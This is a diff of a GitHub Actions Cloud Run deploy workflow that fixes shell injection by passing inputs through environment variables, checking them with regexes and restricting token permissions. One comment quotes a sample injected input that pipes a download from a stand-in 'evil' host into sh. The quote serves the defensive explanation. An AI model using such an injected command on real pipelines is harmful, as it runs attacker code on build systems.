@@ -25,6 +25,10 @@ on:
         default: modern-dairy-api
         required: true
 
+# Least privilege: the job token can read the repo and nothing else.
+permissions:
+  contents: read
+
 jobs:
   deploy:
     runs-on: ubuntu-latest
@@ -46,21 +50,41 @@ jobs:
 
       - uses: google-github-actions/setup-gcloud@v2
 
-      - name: Deploy to Cloud Run (builds from backend/Dockerfile)
+      # Inputs reach the shell as environment variables, never pasted into the
+      # script text: a `${{ }}` expression inside `run:` is substituted before
+      # bash parses it, so an input like `x"; curl evil | sh; "` would run.
+      # Both are also checked against the shapes gcloud accepts.
+      - name: Check inputs
+        env:
+          SERVICE: ${{ github.event.inputs.service }}
+          REGION: ${{ github.event.inputs.region }}
         run: |
-          gcloud run deploy "${{ github.event.inputs.service }}" \
-            --project "${{ secrets.GCP_PROJECT_ID }}" \
-            --region "${{ github.event.inputs.region }}" \
+          [[ "$SERVICE" =~ ^[a-z][a-z0-9-]{0,48}[a-z0-9]$ ]] || { echo "::error::Invalid service name"; exit 1; }
+          [[ "$REGION" =~ ^[a-z]+-[a-z]+[0-9]+$ ]] || { echo "::error::Invalid region"; exit 1; }
+
+      - name: Deploy to Cloud Run (builds from backend/Dockerfile)
+        env:
+          SERVICE: ${{ github.event.inputs.service }}
+          REGION: ${{ github.event.inputs.region }}
+          PROJECT: ${{ secrets.GCP_PROJECT_ID }}
+        run: |
+          gcloud run deploy "$SERVICE" \
+            --project "$PROJECT" \
+            --region "$REGION" \
             --source backend \
             --allow-unauthenticated \
-            --set-env-vars "GCP_PROJECT_ID=${{ secrets.GCP_PROJECT_ID }},NODE_ENV=production" \
+            --set-env-vars "GCP_PROJECT_ID=$PROJECT,NODE_ENV=production" \
             --port 8080 \
             --quiet
 
       - name: Print service URL
+        env:
+          SERVICE: ${{ github.event.inputs.service }}
+          REGION: ${{ github.event.inputs.region }}
+          PROJECT: ${{ secrets.GCP_PROJECT_ID }}
         run: |
-          URL=$(gcloud run services describe "${{ github.event.inputs.service }}" \
-            --project "${{ secrets.GCP_PROJECT_ID }}" --region "${{ github.event.inputs.region }}" \
+          URL=$(gcloud run services describe "$SERVICE" \
+            --project "$PROJECT" --region "$REGION" \
             --format 'value(status.url)')
           echo "Service URL: $URL"
           echo "Set the app's CONFIG.API_BASE to: $URL/api  (see backend/DEPLOY.md step 6)"
